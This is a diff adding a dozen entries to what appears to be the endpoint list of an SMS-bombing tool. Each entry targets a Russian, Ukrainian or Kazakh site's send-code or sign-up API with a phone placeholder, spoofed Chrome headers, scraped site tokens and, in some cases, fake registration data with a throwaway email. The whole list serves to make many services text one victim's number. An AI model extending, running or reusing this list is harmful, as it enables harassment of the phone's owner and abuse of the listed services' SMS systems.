@@ -682,5 +682,254 @@
   "data": {
    "phone": "{phone:+7 (***) ***-**-**}"
   }
+ },
+ {
+  "id": "api-creditkasa-ua",
+  "type": "SMS",
+  "phone_codes": [
+   380
+  ],
+  "method": "GET",
+  "url": "https://api.creditkasa.ua/public/auth/sendAcceptanceCode?productGroup=PDL&phone={full_phone}&brandName=CreditKasa",
+  "headers": {
+   "accept": "application/json, text/plain, */*",
+   "accept-language": "ru,en;q=0.9,en-GB;q=0.8,en-US;q=0.7",
+   "origin": "https://creditkasa.com.ua",
+   "referer": "https://creditkasa.com.ua/",
+   "sec-ch-ua": "\"Google Chrome\";v=\"108\", \"Chromium\";v=\"108\", \"Not=A?Brand\";v=\"24\"",
+   "sec-ch-ua-mobile": "?0",
+   "sec-ch-ua-platform": "\"Windows\"",
+   "sec-fetch-dest": "empty",
+   "sec-fetch-mode": "cors",
+   "sec-fetch-site": "cross-site"
+  }
+ },
+ {
+  "id": "api-privsosed-ru",
+  "type": "SMS",
+  "phone_codes": [
+   7
+  ],
+  "method": "POST",
+  "url": "https://api.privsosed.ru/anketa/api/send-sms/",
+  "headers": {
+   "accept": "*/*",
+   "accept-language": "ru,en;q=0.9,en-GB;q=0.8,en-US;q=0.7",
+   "content-type": "application/json",
+   "origin": "https://privsosed.ru",
+   "referer": "https://privsosed.ru/",
+   "sec-ch-ua": "\"Google Chrome\";v=\"108\", \"Chromium\";v=\"108\", \"Not=A?Brand\";v=\"24\"",
+   "sec-ch-ua-mobile": "?0",
+   "sec-ch-ua-platform": "\"Windows\"",
+   "sec-fetch-dest": "empty",
+   "sec-fetch-mode": "cors",
+   "sec-fetch-site": "same-site"
+  }
+ },
+ {
+  "id": "api-tengo-ua",
+  "type": "SMS",
+  "phone_codes": [
+   380
+  ],
+  "method": "POST",
+  "url": "https://api.tengo.ua/api/v1/user-register?language=uk",
+  "headers": {
+   "accept": "application/json, text/plain, */*",
+   "accept-language": "ru,en;q=0.9,en-GB;q=0.8,en-US;q=0.7",
+   "content-type": "application/json",
+   "device-identificator": "68b4f05d5595b97b76c7c28f8246f830_787882041.1686469655",
+   "network-connection-effective-type": "4g",
+   "origin": "https://tengo.ua",
+   "referer": "https://tengo.ua/",
+   "sec-ch-ua": "\"Google Chrome\";v=\"108\", \"Chromium\";v=\"108\", \"Not=A?Brand\";v=\"24\"",
+   "sec-ch-ua-mobile": "?0",
+   "sec-ch-ua-platform": "\"Windows\"",
+   "sec-fetch-dest": "empty",
+   "sec-fetch-mode": "cors",
+   "sec-fetch-site": "same-site"
+  },
+  "data": {
+   "{\"lastname\":\"\",\"name\":\"\",\"patronymic\":\"\",\"pesel\":\"\",\"mobile\":\" {full_phone}\",\"consents\":[{\"label\":\"Надаю ТОВ \\\"Мілоан\\\" свою <a href": "\\\"https://content.miloan.ua/uploads/elFinder/zgoda_pers_data-14092018.pdf\\\" target=\\\"_blank\\\">згоду на отримання, збереження та обробку моїх персональних даних</a>.\",\"value\":\"f5db295c-1802-4a35-a803-5cbff4038e89\",\"required\":true,\"checked\":true},{\"label\":\"Не заперечую щодо отримання інформаційних повідомлень про новини, пропозиції кредитних продуктів та послуг від ТОВ \\\"Мілоан\\\".\",\"value\":\"442868e1-32e3-47e6-8bc0-1f8a685bc262\",\"required\":false,\"checked\":false}],\"marketing\":{\"channel\":\"site\",\"externalId\":16864696541892,\"instrument\":\"direct\",\"subchannel\":\"tengo\"},\"detectedData\":{\"deviceId\":\"68b4f05d5595b97b76c7c28f8246f830_787882041.1686469655\",\"deviceTypeId\":\"desktop\",\"deviceModel\":\"windows\",\"hashComponents\":\"key=userAgent;value=Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36;key=language;value=ru;key=screenResolution;value=864,1536;key=timezone;value=Europe/Moscow;\",\"screenResolution\":\"864,1536\",\"browser\":\"chrome 108.0.0.0\",\"webLanguage\":\"RU\",\"webCountry\":\"Europe/Moscow\"},\"curSum\":10000,\"curTerm\":15,\"promocode\":\"\"}"
+  }
+ },
+ {
+  "id": "beloris-ru",
+  "type": "SMS",
+  "phone_codes": [
+   7
+  ],
+  "method": "POST",
+  "url": "https://beloris.ru/ajax/users/send_sms_login",
+  "headers": {
+   "accept": "application/json, text/plain, */*",
+   "accept-language": "ru,en;q=0.9,en-GB;q=0.8,en-US;q=0.7",
+   "beloris-token": "4e0a565574502dd315584521af7445c7",
+   "content-type": "application/json;charset=UTF-8",
+   "origin": "https://beloris.ru",
+   "referer": "https://beloris.ru/?r=0.6576217973266996",
+   "sec-ch-ua": "\"Google Chrome\";v=\"108\", \"Chromium\";v=\"108\", \"Not=A?Brand\";v=\"24\"",
+   "sec-ch-ua-mobile": "?0",
+   "sec-ch-ua-platform": "\"Windows\"",
+   "sec-fetch-dest": "empty",
+   "sec-fetch-mode": "cors",
+   "sec-fetch-site": "same-origin",
+   "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36",
+   "x-beloris-ismobile": "false",
+   "x-bl-trust-key": "ded232fa325402b384c18d9290af6ea8",
+   "x-csrf-token;' \\\n  -H 'x-requested-with": "XMLHttpRequest"
+  }
+ },
+ {
+  "id": "ktc-ua",
+  "type": "SMS",
+  "phone_codes": [
+   380
+  ],
+  "method": "POST",
+  "url": "https://ktc.ua/aj",
+  "headers": {
+   "accept": "application/json, text/javascript, */*; q=0.01",
+   "accept-language": "ru,en;q=0.9,en-GB;q=0.8,en-US;q=0.7",
+   "content-type": "application/x-www-form-urlencoded; charset=UTF-8",
+   "origin": "https://ktc.ua",
+   "referer": "https://ktc.ua/",
+   "sec-ch-ua": "\"Google Chrome\";v=\"108\", \"Chromium\";v=\"108\", \"Not=A?Brand\";v=\"24\"",
+   "sec-ch-ua-mobile": "?0",
+   "sec-ch-ua-platform": "\"Windows\"",
+   "sec-fetch-dest": "empty",
+   "sec-fetch-mode": "cors",
+   "sec-fetch-site": "same-origin",
+   "x-requested-with": "XMLHttpRequest"
+  },
+  "data": {
+   "action": "users",
+   "to": "register",
+   "locale": "0",
+   "page": "/",
+   "another_computer": "0",
+   "phone": "0{phone}",
+   "password": "ty54ertthtr553453",
+   "name": "gergergerg gergerge ",
+   "email": "bayeyip588@runfons.com"
+  }
+ },
+ {
+  "id": "login-bilimland-kz",
+  "type": "SMS",
+  "phone_codes": [
+   7
+  ],
+  "method": "POST",
+  "url": "https://login.bilimland.kz/api/v1/registration",
+  "headers": {
+   "Accept": "application/json, text/plain, */*",
+   "Accept-Language": "ru,en;q=0.9,en-GB;q=0.8,en-US;q=0.7",
+   "Connection": "keep-alive",
+   "Content-Type": "application/json;charset=UTF-8",
+   "Origin": "https://login.bilimland.kz",
+   "Referer": "https://login.bilimland.kz/register",
+   "Sec-Fetch-Dest": "empty",
+   "Sec-Fetch-Mode": "cors",
+   "Sec-Fetch-Site": "same-origin",
+   "X-Requested-With": "XMLHttpRequest",
+   "sec-ch-ua": "\"Google Chrome\";v=\"108\", \"Chromium\";v=\"108\", \"Not=A?Brand\";v=\"24\"",
+   "sec-ch-ua-mobile": "?0",
+   "sec-ch-ua-platform": "\"Windows\""
+  }
+ },
+ {
+  "id": "lovilave-com-ua",
+  "type": "SMS",
+  "phone_codes": [
+   380
+  ],
+  "method": "POST",
+  "url": "https://lovilave.com.ua/v2/sign/request",
+  "headers": {
+   "accept": "application/json, text/plain, */*",
+   "accept-language": "uk",
+   "content-type": "application/json",
+   "origin": "https://lovilave.com.ua",
+   "referer": "https://lovilave.com.ua/signin",
+   "sec-ch-ua": "\"Google Chrome\";v=\"108\", \"Chromium\";v=\"108\", \"Not=A?Brand\";v=\"24\"",
+   "sec-ch-ua-mobile": "?0",
+   "sec-ch-ua-platform": "\"Windows\"",
+   "sec-fetch-dest": "empty",
+   "sec-fetch-mode": "cors",
+   "sec-fetch-site": "same-origin"
+  }
+ },
+ {
+  "id": "my-ctrs-com-ua",
+  "type": "SMS",
+  "phone_codes": [
+   380
+  ],
+  "method": "POST",
+  "url": "https://my.ctrs.com.ua/api/v2/signup",
+  "headers": {
+   "accept": "application/json, text/plain, */*",
+   "accept-language": "ru,en;q=0.9,en-GB;q=0.8,en-US;q=0.7",
+   "content-type": "application/json;charset=UTF-8",
+   "origin": "https://www.ctrs.com.ua",
+   "referer": "https://www.ctrs.com.ua/smartfony-mobilnye-telefony/",
+   "sec-ch-ua": "\"Google Chrome\";v=\"108\", \"Chromium\";v=\"108\", \"Not=A?Brand\";v=\"24\"",
+   "sec-ch-ua-mobile": "?0",
+   "sec-ch-ua-platform": "\"Windows\"",
+   "sec-fetch-dest": "empty",
+   "sec-fetch-mode": "cors",
+   "sec-fetch-site": "same-site",
+   "x-app-token": "yF27jwg5orUVo4abrops",
+   "x-locale": "uk"
+  }
+ },
+ {
+  "id": "pwa-api-eva-ua",
+  "type": "SMS",
+  "phone_codes": [
+   380
+  ],
+  "method": "POST",
+  "url": "https://pwa-api.eva.ua/api/user/send-code?storeCode=ua",
+  "headers": {
+   "accept": "application/json, text/plain, */*",
+   "accept-language": "ru,en;q=0.9,en-GB;q=0.8,en-US;q=0.7",
+   "authorization": "Bearer",
+   "content-type": "application/json",
+   "origin": "https://eva.ua",
+   "referer": "https://eva.ua/",
+   "sec-ch-ua": "\"Google Chrome\";v=\"108\", \"Chromium\";v=\"108\", \"Not=A?Brand\";v=\"24\"",
+   "sec-ch-ua-mobile": "?0",
+   "sec-ch-ua-platform": "\"Windows\"",
+   "sec-fetch-dest": "empty",
+   "sec-fetch-mode": "cors",
+   "sec-fetch-site": "same-site",
+   "x-device-type": "mobile"
+  }
+ },
+ {
+  "id": "www-coolclever-ru",
+  "type": "SMS",
+  "phone_codes": [
+   7
+  ],
+  "method": "POST",
+  "url": "https://www.coolclever.ru/v4/site/user/auth/request-code/",
+  "headers": {
+   "accept": "application/json, text/plain, */*",
+   "accept-language": "ru,en;q=0.9,en-GB;q=0.8,en-US;q=0.7",
+   "content-type": "application/json",
+   "origin": "https://www.coolclever.ru",
+   "referer": "https://www.coolclever.ru/",
+   "sec-ch-ua": "\"Google Chrome\";v=\"108\", \"Chromium\";v=\"108\", \"Not=A?Brand\";v=\"24\"",
+   "sec-ch-ua-mobile": "?0",
+   "sec-ch-ua-platform": "\"Windows\"",
+   "sec-fetch-dest": "empty",
+   "sec-fetch-mode": "cors",
+   "sec-fetch-site": "same-origin",
+   "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36",
+   "x-app-platform": "web"
+  }
  }
 ]
